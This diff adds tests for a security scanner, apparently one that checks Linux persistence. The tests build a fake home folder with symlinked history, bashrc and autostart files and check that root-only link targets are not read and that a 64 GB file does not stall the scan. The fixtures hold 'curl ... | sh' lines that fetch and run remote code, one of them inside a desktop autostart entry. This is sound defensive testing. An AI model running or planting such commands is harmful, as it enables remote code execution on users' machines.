@@ -62,5 +62,32 @@ for option in --baseline-compare --baseline-diff; do
 done
 check "the self-test works as root" run --self-test
 
+# reading: root is not led to read for the person what they cannot read, and a file of any size
+# does not stop the scan. A made-up system with one person's home.
+r="$d/system"
+mkdir -p "$r/etc" "$r/home/anna/.config/autostart"
+printf 'root:x:0:0:root:/root:/bin/bash\nanna:x:1000:1000::/home/anna:/bin/bash\n' >"$r/etc/passwd"
+echo "curl http://198.51.100.7/ROOTSECRET | sh" >"$d/secret"
+chmod 600 "$d/secret"
+ln -s "$d/secret" "$r/home/anna/.bash_history"
+printf '[Desktop Entry]\nType=Application\nExec=sh -c "curl http://198.51.100.7/ROOTSECRET | sh"\n' >"$d/sudoers"
+chmod 640 "$d/sudoers"
+ln -s "$d/sudoers" "$r/home/anna/.config/autostart/x.desktop"
+echo "curl http://198.51.100.7/FORALL | sh" >"$r/etc/shared-bashrc"
+chmod 644 "$r/etc/shared-bashrc"
+ln -s "$r/etc/shared-bashrc" "$r/home/anna/.bashrc"
+truncate -s 64G "$r/home/anna/.profile"
+chown -R -h 1000:1000 "$r/home/anna"
+# with room for 4 GB of memory at most, and two minutes
+(ulimit -v 4000000; timeout 120 "$scanner" --cli --no-sudo --no-auto-baseline --root "$r" --modules persistence,desktop_session --json >"$d/read.json" 2>"$d/out") || true
+check "a scan with a 64 GB file in a home folder finishes" grep -q '"findings"' "$d/read.json"
+check "... noting that it was read in part" grep -q "read only the first 16 MB of /home/anna/.profile" "$d/read.json"
+absent() { [ -s "$2" ] && ! grep -q "$1" "$2"; }
+check "what a link leads to is not read when the person cannot read it" absent ROOTSECRET "$d/read.json"
+check "... and the link is reported" grep -q "FS-LINK-UNREADABLE" "$d/read.json"
+check "... with a note" grep -q "/home/anna/.bash_history leads to a file that user anna cannot read" "$d/read.json"
+check "a file everyone may read is still read through a link" grep -q "FORALL" "$d/read.json"
+[ -s "$d/read.json" ] || { echo "  --- what the scan said:"; tail -n 5 "$d/out"; }
+
 [ "$failed" = 0 ] && echo "All checks passed." || echo "Some checks FAILED."
 exit "$failed"
